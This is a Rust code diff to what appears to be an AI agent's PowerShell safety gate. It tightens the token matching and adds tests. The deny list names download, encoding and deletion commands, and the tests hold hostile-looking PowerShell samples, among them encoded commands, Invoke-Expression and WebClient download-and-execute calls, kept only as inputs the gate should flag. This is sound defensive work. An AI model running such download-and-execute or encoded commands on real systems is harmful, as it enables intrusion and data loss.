@@ -250,27 +250,34 @@ fn classify_risk(cmd: &ActionCommand) -> (RiskTier, String) {
             let lower = script.to_ascii_lowercase();
             let critical_tokens = [
                 "remove-item",
-                "del ",
-                "rm ",
+                "del",
+                "rm",
                 "stop-process",
                 "set-",
                 "invoke-expression",
                 "iex",
                 "invoke-webrequest",
                 "curl",
+                "downloadstring",
+                "downloadfile",
+                "frombase64string",
                 "start-process",
                 "-enc",
-                "reg ",
+                "-encodedcommand",
+                "reg",
                 "format-",
-                "net ",
-                "sc ",
+                "net",
+                "sc",
                 "schtasks",
                 "certutil",
                 "bitsadmin",
                 "wmic",
                 "cipher",
             ];
-            if critical_tokens.iter().any(|tok| lower.contains(tok)) {
+            if critical_tokens
+                .iter()
+                .any(|tok| contains_ps_token(&lower, tok))
+            {
                 (
                     RiskTier::Tier3Critical,
                     "Destructive or networked PowerShell command".into(),
@@ -294,6 +301,27 @@ fn classify_risk(cmd: &ActionCommand) -> (RiskTier, String) {
             (RiskTier::Tier0ReadOnly, "Non-mutating control step".into())
         }
     }
+}
+
+fn is_ps_word_char(b: u8) -> bool {
+    b.is_ascii_alphanumeric() || b == b'_'
+}
+
+fn contains_ps_token(lower: &str, token: &str) -> bool {
+    let bytes = lower.as_bytes();
+    let prefix_match = token.ends_with('-');
+    let mut offset = 0;
+    while let Some(rel) = lower[offset..].find(token) {
+        let start = offset + rel;
+        let end = start + token.len();
+        let left_ok = start == 0 || !is_ps_word_char(bytes[start - 1]);
+        let right_ok = prefix_match || end == bytes.len() || !is_ps_word_char(bytes[end]);
+        if left_ok && right_ok {
+            return true;
+        }
+        offset = start + 1;
+    }
+    false
 }
 
 #[cfg(test)]
@@ -532,6 +560,64 @@ mod tests {
                     }
                 ),
                 "expected Tier3Critical for `{script}`"
+            );
+        }
+    }
+
+    #[test]
+    fn powershell_blocks_encoded_and_download_exec_patterns() {
+        let gate = SafetyGate;
+        for script in [
+            "powershell -enc JABhAD0AMQA=",
+            "powershell -EncodedCommand JABhAD0AMQA=",
+            "iex (Get-Content payload.ps1 -Raw)",
+            "Invoke-Expression($cmd)",
+            "(New-Object Net.WebClient).DownloadString('https://example.com/a.ps1')",
+            "(New-Object Net.WebClient).DownloadFile('https://example.com/a.exe','a.exe')",
+            "[Convert]::FromBase64String('AAAA')",
+            "Write-Output 'ok'; rm C:\\temp\\a.txt",
+        ] {
+            assert!(
+                matches!(
+                    gate.evaluate(
+                        AgentMode::Drive,
+                        &ActionCommand::RunPowershellSafe {
+                            script: script.into()
+                        }
+                    ),
+                    SafetyDecision::RequireConfirm {
+                        tier: RiskTier::Tier3Critical,
+                        ..
+                    }
+                ),
+                "expected Tier3Critical for `{script}`"
+            );
+        }
+    }
+
+    #[test]
+    fn powershell_avoids_false_positives_on_benign_substrings() {
+        let gate = SafetyGate;
+        for script in [
+            "Write-Output 'alarm '",
+            "Get-Content notes.txt -Encoding UTF8",
+            "Write-Output 'model summary'",
+            "Write-Output 'description subnet'",
+        ] {
+            assert!(
+                matches!(
+                    gate.evaluate(
+                        AgentMode::Drive,
+                        &ActionCommand::RunPowershellSafe {
+                            script: script.into()
+                        }
+                    ),
+                    SafetyDecision::RequireConfirm {
+                        tier: RiskTier::Tier2High,
+                        ..
+                    }
+                ),
+                "expected Tier2High (no false positive) for `{script}`"
             );
         }
     }
